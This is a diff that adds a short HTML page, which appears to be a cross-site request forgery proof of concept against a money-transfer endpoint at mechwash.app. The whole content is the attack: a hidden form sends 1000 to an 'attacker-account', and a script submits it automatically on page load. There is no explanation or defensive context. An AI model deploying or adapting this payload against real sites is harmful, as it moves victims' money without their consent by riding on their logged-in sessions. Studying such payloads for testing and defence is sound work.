@@ -1,0 +1,5 @@
+<form id="evil-form" method="POST" action="https://mechwash.app/transfer-money/">
+  <input name="amount" value="1000">
+  <input name="to_account" value="attacker-account">
+</form>
+<script>document.getElementById("evil-form").submit();</script>
